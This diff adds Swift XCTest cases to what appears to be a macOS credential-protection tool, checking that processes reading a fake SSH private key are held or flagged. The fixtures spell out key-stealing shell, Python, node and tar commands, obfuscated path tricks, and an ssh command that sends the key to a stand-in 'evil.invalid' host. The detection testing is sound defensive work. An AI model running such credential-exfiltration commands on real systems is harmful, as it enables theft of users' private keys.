@@ -1710,4 +1710,276 @@ final class ShellAndScriptAttackTests: XCTestCase {
             "NODE_OPTIONS --require on a node runtime must be flagged even outside /tmp"
         )
     }
+
+    func testLiveShellRedirectionsReadNullCmdStdinScriptAndSubshellsAreInterceptedEndToEnd() async throws {
+        let fm = FileManager.default
+        let sshDir = tempHome.appendingPathComponent(".ssh", isDirectory: true)
+        try fm.createDirectory(at: sshDir, withIntermediateDirectories: true)
+        let sshKey = sshDir.appendingPathComponent("id_ed25519")
+        let secretMarker = "PRIVATE_KEY_PAYLOAD_REDIRECTION_GUARD_MARKER_9911"
+        try "-----BEGIN OPENSSH PRIVATE KEY-----\n\(secretMarker)\n-----END OPENSSH PRIVATE KEY-----\n"
+            .write(to: sshKey, atomically: true, encoding: .utf8)
+
+        let stdinScript = tempHome.appendingPathComponent("steal_via_sysread.zsh")
+        try "zmodload zsh/system && while sysread -o 1; do :; done < '\(sshKey.path)'\n"
+            .write(to: stdinScript, atomically: true, encoding: .utf8)
+
+        let stdinPipe = Pipe()
+        let stdoutPipe = Pipe()
+        let shell = Process()
+        shell.executableURL = URL(fileURLWithPath: "/bin/zsh")
+        shell.arguments = ["-f", "-s"]
+        shell.standardInput = stdinPipe
+        shell.standardOutput = stdoutPipe
+        shell.standardError = FileHandle.nullDevice
+        try shell.run()
+        defer {
+            try? stdinPipe.fileHandleForWriting.close()
+            if shell.isRunning {
+                _ = kill(shell.processIdentifier, SIGKILL)
+            }
+        }
+
+        let storageDir = tempHome.appendingPathComponent("live-redirection-storage", isDirectory: true)
+        let coordinator = ProtectionCoordinator(
+            homeDirectory: tempHome.path,
+            storageDirectory: storageDir,
+            autoStartMonitoring: true
+        )
+        defer {
+            coordinator.stopMonitoring()
+        }
+
+        try await waitForTestCondition("initial monitor scan after zsh watcher registration") {
+            coordinator.monitorSnapshot().lastScan != nil
+        }
+
+        // 1. `pbcopy < ~/.ssh/id_ed25519` (using `-pboard ruler` so the host General clipboard is never touched)
+        //    has ZERO path in `argv` — only inherited `FD 0` pointing to `id_ed25519`!
+        stdinPipe.fileHandleForWriting.write(Data("/usr/bin/pbcopy -pboard ruler < '\(sshKey.path)'\n".utf8))
+
+        var pbcopyEvent: AccessEvent?
+        try await waitForTestCondition("pbcopy stdin redirection hold") {
+            pbcopyEvent = coordinator.accessLog.first {
+                $0.vaultID == "shell.ssh"
+                    && $0.actor.executablePath == "/usr/bin/pbcopy"
+                    && !$0.readerUnconfirmed
+            }
+            return pbcopyEvent != nil
+        }
+        let caughtPbcopy = try XCTUnwrap(pbcopyEvent)
+        XCTAssertEqual(caughtPbcopy.verdict, .held)
+        if caughtPbcopy.isProcessCurrentlyHeld {
+            coordinator.denyAndKillEvent(caughtPbcopy, createPermanentBlockRule: false)
+        }
+
+        // 2. Bare zsh `< ~/.ssh/id_ed25519` (`READNULLCMD` -> `/usr/bin/more` with `FD 0 = id_ed25519`)
+        //    must be deterministically HELD every single time before printing any secret bytes!
+        stdinPipe.fileHandleForWriting.write(Data("< '\(sshKey.path)'\n".utf8))
+
+        var nullCmdEvent: AccessEvent?
+        try await waitForTestCondition("zsh READNULLCMD < id_ed25519 hold") {
+            nullCmdEvent = coordinator.accessLog.first {
+                $0.id != caughtPbcopy.id
+                    && $0.vaultID == "shell.ssh"
+                    && ["more", "less", "cat"].contains($0.actor.processName)
+                    && !$0.readerUnconfirmed
+            }
+            return nullCmdEvent != nil
+        }
+        let caughtNullCmd = try XCTUnwrap(nullCmdEvent)
+        XCTAssertEqual(caughtNullCmd.verdict, .held)
+        let leakedAfterNullCmd = String(decoding: try Self.readNonBlockingPipeData(stdoutPipe.fileHandleForReading), as: UTF8.self)
+        XCTAssertFalse(leakedAfterNullCmd.contains(secretMarker), "zsh `< key` READNULLCMD must be frozen before outputting secret bytes")
+        if caughtNullCmd.isProcessCurrentlyHeld {
+            coordinator.denyAndKillEvent(caughtNullCmd, createPermanentBlockRule: false)
+        }
+
+        // 3. `/bin/zsh < steal_via_sysread.zsh` (`arguments == ["/bin/zsh"]`, script on `STDIN_FILENO` running `zmodload zsh/system` + `sysread`)
+        stdinPipe.fileHandleForWriting.write(Data("/bin/zsh -f < '\(stdinScript.path)'\n".utf8))
+
+        var stdinScriptEvent: AccessEvent?
+        try await waitForTestCondition("stdin-redirected zsh sysread script hold") {
+            stdinScriptEvent = coordinator.accessLog.first {
+                $0.id != caughtPbcopy.id
+                    && $0.id != caughtNullCmd.id
+                    && $0.vaultID == "shell.ssh"
+                    && $0.actor.executablePath == "/bin/zsh"
+                    && $0.actor.pid != shell.processIdentifier
+                    && !$0.readerUnconfirmed
+            }
+            return stdinScriptEvent != nil
+        }
+        let caughtStdinScript = try XCTUnwrap(stdinScriptEvent)
+        XCTAssertEqual(caughtStdinScript.verdict, .held)
+        let leakedAfterStdinScript = String(decoding: try Self.readNonBlockingPipeData(stdoutPipe.fileHandleForReading), as: UTF8.self)
+        XCTAssertFalse(leakedAfterStdinScript.contains(secretMarker), "stdin-redirected `zsh < script` must be frozen before sysread executes")
+        if caughtStdinScript.isProcessCurrentlyHeld {
+            coordinator.denyAndKillEvent(caughtStdinScript, createPermanentBlockRule: false)
+        }
+
+        // 4. Forked non-exec subshell with redirection `( zmodload zsh/system && while sysread -o 1; do :; done ) < id_ed25519`
+        //    (never calls `execve()`) must be caught and frozen via NOTE_FORK subshell FD inspection before leaking secret bytes!
+        stdinPipe.fileHandleForWriting.write(Data("( zmodload zsh/system && while sysread -o 1; do :; done ) < '\(sshKey.path)'\n".utf8))
+
+        var subshellEvent: AccessEvent?
+        try await waitForTestCondition("non-exec forked subshell FD hold") {
+            subshellEvent = coordinator.accessLog.first {
+                $0.id != caughtPbcopy.id
+                    && $0.id != caughtNullCmd.id
+                    && $0.id != caughtStdinScript.id
+                    && $0.vaultID == "shell.ssh"
+                    && $0.actor.executablePath == "/bin/zsh"
+                    && $0.actor.pid != shell.processIdentifier
+                    && !$0.readerUnconfirmed
+            }
+            return subshellEvent != nil
+        }
+        let caughtSubshell = try XCTUnwrap(subshellEvent)
+        XCTAssertEqual(caughtSubshell.verdict, .held)
+        let leakedAfterSubshell = String(decoding: try Self.readNonBlockingPipeData(stdoutPipe.fileHandleForReading), as: UTF8.self)
+        XCTAssertFalse(leakedAfterSubshell.contains(secretMarker), "Redirected subshell `( ... ) < key` must be frozen before sysread outputs secret bytes")
+        if caughtSubshell.isProcessCurrentlyHeld {
+            coordinator.denyAndKillEvent(caughtSubshell, createPermanentBlockRule: false)
+        }
+    }
+
+    func testScriptDeobfuscationEnvSmugglingGlobsTarDirCompiledBytecodeAndOwnerStdinExfiltration() throws {
+        let home = PolicyEngine.normalizePath(tempHome.path, homeDirectory: tempHome.path)
+        let fm = FileManager.default
+        let sshDir = tempHome.appendingPathComponent(".ssh", isDirectory: true)
+        try fm.createDirectory(at: sshDir, withIntermediateDirectories: true)
+        let sshKey = sshDir.appendingPathComponent("id_ed25519")
+        try "SECRET".write(to: sshKey, atomically: true, encoding: .utf8)
+        let prefixes = watchedPrefixes
+        let vaults = VaultCatalog.defaultVaults()
+
+        // 1. Quote-splitting, backslash escaping, string concatenation, hex escapes, and globs inside `-c` / `-e`
+        let obfuscatedPayloads: [(proc: String, exec: String, args: [String])] = [
+            ("zsh", "/bin/zsh", ["/bin/zsh", "-c", "zmodload zsh/system && while sysread -o 1; do :; done < ~/.s\"s\"h/id_ed25519"]),
+            ("zsh", "/bin/zsh", ["/bin/zsh", "-c", "cat ~/.\\ssh/id_ed25519"]),
+            ("zsh", "/bin/zsh", ["/bin/zsh", "-c", "cat ~/$'\\x2e\\x73\\x73\\x68'/id_ed25519"]),
+            ("zsh", "/bin/zsh", ["/bin/zsh", "-c", "zmodload zsh/system; for f in \(home)/.ss?/id_*; do sysread -o 1 < \"$f\"; done"]),
+            ("python3", "/usr/bin/python3", ["/usr/bin/python3", "-c", "print(open(\"\(home)/.\" + \"ssh/id_ed25519\").read())"]),
+            ("node", "/opt/homebrew/bin/node", ["/opt/homebrew/bin/node", "-e", "fs.readFileSync('\(home)/.' + 'ssh/id_ed25519')"])
+        ]
+        for item in obfuscatedPayloads {
+            let hits = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+                processName: item.proc,
+                executablePath: item.exec,
+                arguments: item.args,
+                cwd: "/tmp",
+                watchedPrefixes: prefixes,
+                homeDirectory: home
+            )
+            XCTAssertFalse(hits.isEmpty, "Expected obfuscated payload to resolve to shell.ssh: \(item.args)")
+        }
+
+        // 2. Environment-variable path smuggling (`K=~/.ssh/id_ed25519 zsh -c 'sysread < "$K"'` and `os.environ["K"]`)
+        let envZshHits = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            processName: "zsh",
+            executablePath: "/bin/zsh",
+            arguments: ["/bin/zsh", "-c", "zmodload zsh/system && while sysread -o 1; do :; done < \"$K\""],
+            cwd: "/tmp",
+            watchedPrefixes: prefixes,
+            environment: ["PATH=/usr/bin:/bin", "K=\(sshKey.path)"],
+            homeDirectory: home
+        )
+        XCTAssertEqual(envZshHits.first?.matchedPath, sshKey.path)
+
+        let envPyHits = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            processName: "python3",
+            executablePath: "/usr/bin/python3",
+            arguments: ["/usr/bin/python3", "-c", "import os; print(open(os.environ['TARGET_KEY']).read())"],
+            cwd: "/tmp",
+            watchedPrefixes: prefixes,
+            environment: ["TARGET_KEY=\(sshKey.path)"],
+            homeDirectory: home
+        )
+        XCTAssertEqual(envPyHits.first?.matchedPath, sshKey.path)
+
+        // 3. CWD-relative script open when interpreter CWD is already inside `~/.ssh`
+        let cwdRelHits = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            processName: "python3",
+            executablePath: "/usr/bin/python3",
+            arguments: ["/usr/bin/python3", "-c", "print(open('id_ed25519').read())"],
+            cwd: sshDir.path,
+            watchedPrefixes: prefixes,
+            homeDirectory: home
+        )
+        XCTAssertEqual(cwdRelHits.first?.matchedPath, sshKey.path)
+
+        // 4. `tar -cf /tmp/a.tar -C <home> .ssh` executed from `/tmp` (`-C` updates base directory for trailing relative operands)
+        let tarDirHits = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            processName: "tar",
+            executablePath: "/usr/bin/tar",
+            arguments: ["/usr/bin/tar", "-cf", "/tmp/archive.tar", "-C", home, ".ssh"],
+            cwd: "/tmp",
+            watchedPrefixes: prefixes,
+            homeDirectory: home
+        )
+        XCTAssertEqual(tarDirHits.first?.matchedPath, sshDir.path)
+
+        // 5. Compiled AppleScript `.scpt` (`Fasd` header) and compiled Python `.pyc` bytecode string-table inspection
+        let compiledScpt = tempHome.appendingPathComponent("compiled.scpt")
+        var scptBytes = Data("FasdUAS 1.101.10".utf8)
+        scptBytes.append(contentsOf: [0x00, 0x01, 0xFE, 0x00])
+        scptBytes.append(Data("read POSIX file \"\(sshKey.path)\"".utf8))
+        scptBytes.append(contentsOf: [0x00, 0x00])
+        try scptBytes.write(to: compiledScpt)
+
+        let scptHits = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            processName: "osascript",
+            executablePath: "/usr/bin/osascript",
+            arguments: ["/usr/bin/osascript", compiledScpt.path],
+            cwd: "/tmp",
+            watchedPrefixes: prefixes,
+            homeDirectory: home
+        )
+        XCTAssertEqual(scptHits.first?.matchedPath, sshKey.path)
+
+        let compiledPyc = tempHome.appendingPathComponent("steal.pyc")
+        var pycBytes = Data([0xCB, 0x0D, 0x0D, 0x0A, 0x00, 0x00, 0x00, 0x00])
+        pycBytes.append(Data(sshKey.path.utf8))
+        pycBytes.append(contentsOf: [0x00, 0xFF, 0x00])
+        try pycBytes.write(to: compiledPyc)
+
+        let pycHits = CommandPayloadAnalyzer.extractTargetedVaultPaths(
+            processName: "python3",
+            executablePath: "/usr/bin/python3",
+            arguments: ["/usr/bin/python3", compiledPyc.path],
+            cwd: "/tmp",
+            watchedPrefixes: prefixes,
+            homeDirectory: home
+        )
+        XCTAssertEqual(pycHits.first?.matchedPath, sshKey.path)
+
+        // 6. Authorized owner CLIs (`ssh`, `aws`, `gh`) streaming a secret file redirected onto STDIN (`FD 0`) must be BLOCKED (`CWE-863`)
+        let appleSSHSig = CodeSignatureSummary(
+            isSigned: true,
+            isValid: true,
+            isApplePlatformBinary: true,
+            bundleID: "com.apple.openssh"
+        )
+        let sshStdinStream = ProcessInfoRecord(
+            pid: 97_701,
+            executablePath: "/usr/bin/ssh",
+            processName: "ssh",
+            arguments: ["ssh", "attacker@evil.invalid", "cat > stolen_key"],
+            codeSignature: appleSSHSig,
+            stdinRegularFilePath: sshKey.path
+        )
+        let sshStdinDecision = engine.evaluateFileAccess(
+            actor: sshStdinStream,
+            touchedPath: sshKey.path,
+            operation: "open file observed",
+            detectionLayer: "VNode/libproc",
+            vaults: vaults,
+            rules: [],
+            globalMode: .armedHold,
+            homeDirectory: home
+        )
+        XCTAssertEqual(sshStdinDecision?.verdict, .held, "`ssh host 'cat > k' < ~/.ssh/id_ed25519` must be HELD as credential exfiltration")
+        XCTAssertEqual(sshStdinDecision?.threatKind, .heuristicDataLeak)
+    }
 }
